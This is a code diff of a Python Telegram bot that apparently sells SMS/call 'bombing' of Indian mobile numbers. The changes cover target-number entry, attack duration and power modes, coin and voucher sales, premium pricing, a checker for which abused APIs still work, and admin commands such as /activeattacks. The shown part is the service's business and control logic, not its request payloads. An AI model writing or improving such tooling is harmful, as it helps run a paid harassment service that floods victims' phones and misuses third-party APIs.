-        logger.error("API checker error: %s", e)
-    finally:
-        if session:
-            await session.close()
-
-    working = [r for r in results if r[2]]
-    broken = [r for r in results if not r[2]]
-
-    summary_lines = [
-        "🔍 <b>API CHECKER RESULTS</b>",
-        "━━━━━━━━━━━━━━━━━━━━",
-        f"Total tested: <b>{len(results)}</b>",
-        f"✅ Working: <b>{len(working)}</b>",
-        f"❌ Failed: <b>{len(broken)}</b>",
-        "━━━━━━━━━━━━━━━━━━━━",
-    ]
-    if working:
-        summary_lines.append("<b>✅ WORKING:</b>")
-        for name, url, ok, sc, err, lat in working[:30]:
-            summary_lines.append(f"• {name} — {sc} ({lat}ms)")
-    if broken:
-        summary_lines.append("")
-        summary_lines.append("<b>❌ FAILED:</b>")
-        for name, url, ok, sc, err, lat in broken[:30]:
-            summary_lines.append(f"• {name} — {err[:80]}")
-    summary_lines.append("")
-    summary_lines.append("📄 Full report attached as file.")
-
-    txt_lines = [
-        f"API Check Report — {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}",
-        "=" * 60,
-        f"Total: {len(results)} | Working: {len(working)} | Failed: {len(broken)}",
-        "",
-        "WORKING APIs:",
-        "=" * 60,
-    ]
-    for name, url, ok, sc, err, lat in working:
-        txt_lines.append(f"[OK] {name}")
-        txt_lines.append(f"     URL: {url}")
-        txt_lines.append(f"     Status: {sc} | Latency: {lat}ms")
-        txt_lines.append("")
-    txt_lines.append("")
-    txt_lines.append("FAILED APIs:")
-    txt_lines.append("=" * 60)
-    for name, url, ok, sc, err, lat in broken:
-        txt_lines.append(f"[FAIL] {name}")
-        txt_lines.append(f"     URL: {url}")
-        txt_lines.append(f"     Status: {sc} | Error: {err}")
-        txt_lines.append(f"     Latency: {lat}ms")
-        txt_lines.append("")
-
-    txt_content = "\n".join(txt_lines)
-
-    try:
-        await status_msg.edit_text("\n".join(summary_lines), parse_mode="HTML")
-    except Exception:
-        pass
-
-    try:
-        file_bytes = io.BytesIO(txt_content.encode("utf-8"))
-        fname = f"api_check_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
-        await context.bot.send_document(
-            chat_id=ADMIN_ID,
-            document=InputFile(file_bytes, filename=fname),
-            caption="📄 Detailed API Check Report",
-        )
-    except Exception as e:
+        logger.exception("Admin callback error for data=%s", data)
         try:
-            await context.bot.send_message(ADMIN_ID, f"❌ Failed to send report: {e}")
+            await query.edit_message_text(
+                f"❌ Error processing: <code>{e}</code>",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
         except Exception:
             pass
 
@@ -4245,9 +4314,10 @@ async def _run_api_checker(context, status_msg):
 # ==========================================
 # 💬 TEXT MESSAGE HANDLER
 # ==========================================
-async def handle_message(update, context):
+async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not update.message or not update.message.text:
         return
+
     user = update.effective_user
     user_id = user.id
     text = update.message.text.strip()
@@ -4273,9 +4343,6 @@ async def handle_message(update, context):
     if text == "👤 Account & Referrals":
         await show_account_info(update, context)
         return
-    if text == "🏓 Ping":
-        await ping_cmd(update, context)
-        return
     if text == "🛠 Admin Panel" and bomber.is_admin(user_id):
         await open_admin_panel(update, context)
         return
@@ -4283,17 +4350,17 @@ async def handle_message(update, context):
     state = bomber.user_states.get(user_id)
     if not state:
         return
+
     step = state.get("step")
 
     # ===== CUSTOM DURATION =====
     if step == "awaiting_custom_duration":
         if not text.isdigit():
-            await update.message.reply_text("❌ Enter a valid number.")
+            await update.message.reply_text(f"❌ Enter a valid number between 1 and {PREMIUM_DURATION}.")
             return
         mins = int(text)
-        max_dur = bomber.get_max_duration(user_id)
-        if mins < 1 or mins > max_dur:
-            await update.message.reply_text(f"❌ Duration must be between 1 and {max_dur} minutes.")
+        if mins < 1 or mins > PREMIUM_DURATION:
+            await update.message.reply_text(f"❌ Duration must be between 1 and {PREMIUM_DURATION} minutes.")
             return
         bomber.user_states[user_id] = {"step": "awaiting_power", "duration": mins}
         await show_power_menu(update, context, mins)
@@ -4302,8 +4369,9 @@ async def handle_message(update, context):
     # ===== TARGET PHONE =====
     if step == "awaiting_phone":
         if not text.isdigit() or len(text) != 10:
-            await update.message.reply_text("❌ Send a valid <b>10-digit</b> Indian mobile number.", parse_mode="HTML")
+            await update.message.reply_text("❌ Please send a valid <b>10-digit</b> Indian mobile number.", parse_mode="HTML")
             return
+
         duration = state.get("duration", NORMAL_DURATION)
         power = state.get("power", "100")
         bomber.user_states.pop(user_id, None)
@@ -4311,17 +4379,17 @@ async def handle_message(update, context):
         await update.message.reply_text(result_msg, parse_mode="HTML")
         return
 
-    # ===== VOUCHER REDEEM =====
+    # ===== VOUCHER CODE INPUT =====
     if step == "awaiting_voucher_code":
         bomber.user_states.pop(user_id, None)
         code = text.strip().upper()
         result = bomber.db.redeem_voucher(code, user_id)
         if "error" in result:
             error_msgs = {
-                "not_found": "❌ Voucher code not found.",
-                "expired": "❌ Voucher expired.",
-                "used_up": "❌ Voucher fully used.",
-                "already_redeemed": "❌ Already redeemed by you.",
+                "not_found": "❌ Voucher code not found. Check the code and try again.",
+                "expired": "❌ This voucher has expired.",
+                "used_up": "❌ This voucher has been fully used up.",
+                "already_redeemed": "❌ You've already redeemed this voucher.",
             }
             await update.message.reply_text(error_msgs.get(result["error"], "❌ Invalid voucher."))
             return
@@ -4367,7 +4435,7 @@ async def handle_message(update, context):
                 )
             else:
                 await update.message.reply_text(
-                    "❌ Use <code>&lt;user_id&gt; &lt;days&gt;</code> or <code>revoke &lt;user_id&gt;</code>.",
+                    "❌ Invalid format. Use <code>&lt;user_id&gt; &lt;days&gt;</code> or <code>revoke &lt;user_id&gt;</code>.",
                     parse_mode="HTML",
                 )
             return
@@ -4385,7 +4453,10 @@ async def handle_message(update, context):
                     bomber.db.set_ban_status(tid, False)
                     await update.message.reply_text(f"✅ Unbanned <code>{tid}</code>.", parse_mode="HTML")
                     return
-            await update.message.reply_text("❌ Use <code>ban &lt;id&gt;</code> or <code>unban &lt;id&gt;</code>.", parse_mode="HTML")
+            await update.message.reply_text(
+                "❌ Invalid format. Use <code>ban &lt;id&gt;</code> or <code>unban &lt;id&gt;</code>.",
+                parse_mode="HTML",
+            )
             return
 
         if step == "admin_channel_action":
@@ -4395,36 +4466,28 @@ async def handle_message(update, context):
                 ch = parts[1]
                 link = parts[2] if len(parts) > 2 else ""
                 title = ch
-                extra_note = ""
                 try:
                     lookup = int(ch) if ch.lstrip("-").isdigit() else ch
                     chat_obj = await context.bot.get_chat(lookup)
                     title = chat_obj.title or ch
-                    if not link:
-                        if chat_obj.username:
-                            link = f"https://t.me/{chat_obj.username}"
-                        else:
-                            try:
-                                link = await context.bot.export_chat_invite_link(lookup)
-                            except Exception as ex:
-                                extra_note = (
-                                    f"\n⚠️ Could not auto-generate invite link: <code>{ex}</code>\n"
-                                    f"Please re-add with link: <code>add {ch} https://t.me/+xxxxx</code>"
-                                )
-                except Exception as ex:
-                    extra_note = f"\n⚠️ Could not access chat: <code>{ex}</code>"
+                    if not link and getattr(chat_obj, "username", None):
+                        link = f"https://t.me/{chat_obj.username}"
+                except Exception:
+                    pass
                 bomber.db.add_force_channel(ch, title=title, invite_link=link)
-                msg = f"📢 Added channel: <b>{title}</b> (<code>{ch}</code>)"
-                if link:
-                    msg += f"\n🔗 {link}"
-                msg += extra_note
-                await update.message.reply_text(msg, parse_mode="HTML")
+                await update.message.reply_text(
+                    f"📢 Added force-join: <b>{title}</b> (<code>{ch}</code>)",
+                    parse_mode="HTML",
+                )
                 return
             if len(parts) == 2 and parts[0].lower() == "remove":
                 bomber.db.remove_force_channel(parts[1])
-                await update.message.reply_text(f"🗑 Removed <code>{parts[1]}</code>.", parse_mode="HTML")
+                await update.message.reply_text(f"🗑 Removed channel <code>{parts[1]}</code>.", parse_mode="HTML")
                 return
-            await update.message.reply_text("❌ Use <code>add @channel [link]</code> or <code>remove @channel</code>.", parse_mode="HTML")
+            await update.message.reply_text(
+                "❌ Use <code>add @channel</code> (or <code>add -100xxxx</code>) or <code>remove &lt;id&gt;</code>.",
+                parse_mode="HTML",
+            )
             return
 
         if step == "admin_broadcast_text":
@@ -4440,34 +4503,36 @@ async def handle_message(update, context):
                 except Exception:
                     failed += 1
             bomber.db.log_activity(user_id, "BROADCAST", f"sent={sent} failed={failed}")
-            try:
-                await status_msg.edit_text(
-                    f"✅ Broadcast complete: <b>{sent}</b> sent, <b>{failed}</b> failed.",
-                    parse_mode="HTML",
-                )
-            except Exception:
-                pass
+            await status_msg.edit_text(
+                f"✅ Broadcast complete: <b>{sent}</b> sent, <b>{failed}</b> failed.",
+                parse_mode="HTML",
+            )
             return
 
         if step == "admin_gen_voucher":
             bomber.user_states.pop(user_id, None)
             parts = text.split()
             if len(parts) < 2 or not parts[0].isdigit() or not parts[1].isdigit():
-                await update.message.reply_text("❌ Use <code>coins uses [days]</code>", parse_mode="HTML")
+                await update.message.reply_text(
+                    "❌ Invalid format. Use: <code>coins uses [days]</code>",
+                    parse_mode="HTML",
+                )
                 return
             coins = int(parts[0])
             uses = int(parts[1])
             days = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else None
+
             if coins < 1 or uses < 1:
-                await update.message.reply_text("❌ Coins and uses must be positive.")
+                await update.message.reply_text("❌ Coins and uses must be positive integers.")
                 return
             if days is not None and days < 1:
-                await update.message.reply_text("❌ Days must be positive.")
+                await update.message.reply_text("❌ Days must be a positive integer.")
                 return
+
             expiry = (datetime.now() + timedelta(days=days)).isoformat() if days else None
             code = bomber.db.create_voucher(coins, uses, expiry, user_id)
             if not code:
-                await update.message.reply_text("❌ Failed to generate code.")
+                await update.message.reply_text("❌ Failed to generate unique voucher code. Try again.")
                 return
             exp_str = f"{days} days" if days else "Never"
             await update.message.reply_text(
@@ -4475,10 +4540,10 @@ async def handle_message(update, context):
                 f"━━━━━━━━━━━━━━━━━━━━\n"
                 f"🎟 <b>Code:</b> <code>{code}</code>\n"
                 f"🪙 <b>Coins:</b> {coins}\n"
-                f"🎯 <b>Uses:</b> {uses}\n"
+                f"🎯 <b>Total Uses:</b> {uses}\n"
                 f"📅 <b>Expires:</b> {exp_str}\n"
                 f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"Users redeem: <code>/redeem {code}</code>",
+                f"Users redeem with: <code>/redeem {code}</code>",
                 parse_mode="HTML",
             )
             return
@@ -4487,7 +4552,10 @@ async def handle_message(update, context):
             bomber.user_states.pop(user_id, None)
             parts = text.split()
             if len(parts) != 2 or not parts[0].isdigit() or not parts[1].isdigit():
-                await update.message.reply_text("❌ Use <code>&lt;user_id&gt; &lt;amount&gt;</code>", parse_mode="HTML")
+                await update.message.reply_text(
+                    "❌ Invalid format. Use: <code>&lt;user_id&gt; &lt;amount&gt;</code>",
+                    parse_mode="HTML",
+                )
                 return
             tid, amount = int(parts[0]), int(parts[1])
             if amount < 1:
@@ -4495,42 +4563,59 @@ async def handle_message(update, context):
                 return
             new_bal = bomber.db.add_coins(tid, amount, "coin_add")
             await update.message.reply_text(
-                f"🪙 Gave <b>{amount} coins</b> to <code>{tid}</code>.\nNew balance: <b>{new_bal}</b>",
+                f"🪙 Gave <b>{amount} coins</b> to <code>{tid}</code>.\n"
+                f"New balance: <b>{new_bal}</b>",
                 parse_mode="HTML",
             )
             return
 
-        if step == "admin_edit_price":
+        if step == "admin_set_price":
             bomber.user_states.pop(user_id, None)
             parts = text.split(maxsplit=1)
             if len(parts) != 2:
-                await update.message.reply_text("❌ Use: <code>10day ₹99</code>", parse_mode="HTML")
-                return
-            key_raw, value = parts[0].lower().strip(), parts[1].strip()
-            key_map = {
-                "10day": "price_10day",
-                "30day": "price_30day",
-                "365day": "price_365day",
-                "botsrc": "price_bot_src",
-            }
-            if key_raw not in key_map:
                 await update.message.reply_text(
-                    "❌ Unknown key. Use one of: <code>10day</code>, <code>30day</code>, <code>365day</code>, <code>botsrc</code>",
+                    "❌ Invalid format. Use: <code>&lt;key&gt; &lt;price&gt;</code>",
                     parse_mode="HTML",
                 )
                 return
-            setting_key = key_map[key_raw]
-            bomber.db.set_setting(setting_key, value)
+            item, price = parts[0].strip(), parts[1].strip()
+            if item not in PURCHASE_CATALOG:
+                await update.message.reply_text(
+                    f"❌ Unknown item. Valid: {', '.join(PURCHASE_CATALOG.keys())}"
+                )
+                return
+            bomber.db.set_price(item, price)
             await update.message.reply_text(
-                f"✅ Updated <code>{setting_key}</code> to <b>{value}</b>.\n"
-                "Users will now see the new price.",
+                f"✅ Price updated:\n<b>{PURCHASE_CATALOG[item]['name']}</b> → <b>{price}</b>",
+                parse_mode="HTML",
+            )
+            return
+
+        if step == "admin_set_power":
+            bomber.user_states.pop(user_id, None)
+            parts = text.split()
+            if len(parts) != 2 or not parts[0].isdigit():
+                await update.message.reply_text(
+                    "❌ Invalid format. Use: <code>&lt;user_id&gt; &lt;modes&gt;</code>",
+                    parse_mode="HTML",
+                )
+                return
+            tid = int(parts[0])
+            modes = [m.strip() for m in parts[1].split(",") if m.strip()]
+            if not modes:
+                await update.message.reply_text("❌ Invalid modes.")
+                return
+            bomber.db.set_allowed_power_modes(tid, modes)
+            final_modes = bomber.db.get_allowed_power_modes(tid)
+            await update.message.reply_text(
+                f"✅ Power modes set for <code>{tid}</code>: <b>{', '.join(final_modes)}</b>",
                 parse_mode="HTML",
             )
             return
 
 
 # ==========================================
-# 🏁 MAIN
+# 🏁 MAIN EXECUTION
 # ==========================================
 def main():
     loop = asyncio.new_event_loop()
@@ -4562,13 +4647,21 @@ def main():
     app.add_handler(CommandHandler("genvoucher", gen_voucher_cmd))
     app.add_handler(CommandHandler("delvoucher", del_voucher_cmd))
     app.add_handler(CommandHandler("givecoins", give_coins_cmd))
-    app.add_handler(CommandHandler("maintenance", maintenance_cmd))
 
+    # New admin commands
+    app.add_handler(CommandHandler("activeattacks", active_attacks_cmd))
+    app.add_handler(CommandHandler("maintenance", maintenance_cmd))
+    app.add_handler(CommandHandler("setprice", set_price_cmd))
+    app.add_handler(CommandHandler("setpower", set_power_cmd))
+    app.add_handler(CommandHandler("checkapis", check_apis_cmd))
+    app.add_handler(CommandHandler("exportdb", export_db_cmd))
+
+    # Callbacks & text
     app.add_handler(CallbackQueryHandler(handle_callback))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
 
     logger.info("Bot is running...")
-    app.run_polling(drop_pending_updates=True)
+    app.run_polling()
 
 
 if __name__ == "__main__":
